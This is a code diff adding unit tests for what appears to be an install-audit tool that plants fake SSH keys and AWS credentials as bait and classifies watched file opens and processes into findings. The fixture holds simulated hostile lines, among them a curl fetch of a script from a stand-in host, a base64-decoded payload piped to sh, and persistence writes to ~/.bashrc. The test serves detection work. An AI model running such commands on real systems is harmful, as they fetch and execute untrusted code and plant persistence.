@@ -1284,4 +1284,90 @@ for (let n = 2; n < 20; n++)
   assert.equal(short.done, false);
   assert.ok(short.held.includes("c") && short.held.length > 1);
 }
+{
+  // Install audits: fresh fakes each run, and what the watcher saw turned into findings.
+  const { baits, verdict, report } = await import("../plugin/server/audit.mjs");
+  const a = baits("/work/app"),
+    b = baits("/work/app");
+  assert.ok(a[".ssh/id_ed25519"].startsWith("-----BEGIN OPENSSH " + "PRIVATE KEY-----\n"));
+  assert.match(a[".aws/credentials"], /aws_access_key_id = AKIA[A-Z2-7]{16}\n/);
+  assert.ok("@/work/app/.env" in a);
+  assert.notEqual(a[".aws/credentials"], b[".aws/credentials"]);
+  const H = "/root",
+    planted = [H + "/.ssh/id_ed25519", H + "/.netrc", "/work/.env"],
+    p = (cmd, pid = 9) => ({ pid, ppid: 1, cmd });
+  const seen = {
+    home: H,
+    kind: "npm",
+    planted,
+    opens: { [H + "/.ssh/id_ed25519"]: 1, [H + "/.ssh/"]: 2, [H + "/.bashrc"]: 1 },
+    procs: [
+      p(["npm install"]),
+      p(["sh", "-c", "node install.js"]),
+      p(["node", "install.js"]),
+      p(["/usr/bin/curl", "-s", "http://x.example/a.sh"]),
+      p(["sh", "-c", "mkdir -p \"$(dirname '/odgra/cmd')\" && cat > '/odgra/cmd'"]),
+      p(["python3", "/odgra/spy.py", "[]"]),
+      p(["sh", "-c", "echo aGk= | base64 -d | sh"]),
+      p(["git", "ls-remote", "ssh://git@github.com/a/b.git"]),
+    ],
+    files: [H + "/.bashrc", "/tmp/x", H + "/.ssh/id_ed25519", "/usr/local/bin/helper"],
+    self: ["cd '/work' && rm -rf node_modules"],
+    hostile: ["installing reached bad.example, known as hostile: feed"],
+  };
+  const v = verdict(seen);
+  assert.deepEqual(v.secrets, ["~/.ssh/id_ed25519"]);
+  assert.deepEqual(v.persist, ["~/.bashrc", "/usr/local/bin/helper"]);
+  assert.deepEqual(v.other, ["/tmp/x"]);
+  assert.deepEqual(v.scripts, ["node install.js", "echo aGk= | base64 -d | sh"]);
+  assert.deepEqual(v.shady, [
+    "/usr/bin/curl -s http://x.example/a.sh",
+    "sh -c echo aGk= | base64 -d | sh",
+  ]);
+  assert.deepEqual(v.ran, [["curl", 1]]);
+  assert.equal(v.danger.length, 6);
+  assert.deepEqual(
+    verdict({
+      ...seen,
+      kind: "pip",
+      opens: { [H + "/.netrc"]: 1 },
+      procs: [],
+      files: [],
+      hostile: [],
+    }).usual,
+    ["~/.netrc"],
+  );
+  assert.deepEqual(
+    verdict({
+      ...seen,
+      kind: "npm",
+      opens: { [H + "/.netrc"]: 1 },
+      procs: [],
+      files: [],
+      hostile: [],
+    }).secrets,
+    ["~/.netrc"],
+  );
+  const clean = verdict({
+      ...seen,
+      opens: {},
+      procs: [p(["npm install"])],
+      files: [],
+      hostile: [],
+    }),
+    r = report(clean, {
+      head: "Installed x.",
+      kind: "pip",
+      installScripts: [],
+      net: "",
+      inotify: true,
+      planted: 3,
+    });
+  assert.match(r, /Nothing alarming: no planted secret was opened, nothing/);
+  assert.match(r, /Every package came as a wheel/);
+  assert.match(
+    report(clean, { head: "h", kind: "npm", installScripts: [], inotify: false, planted: 3 }),
+    /opened \(could not be watched here\)/,
+  );
+}
 console.log("unit: all passed");
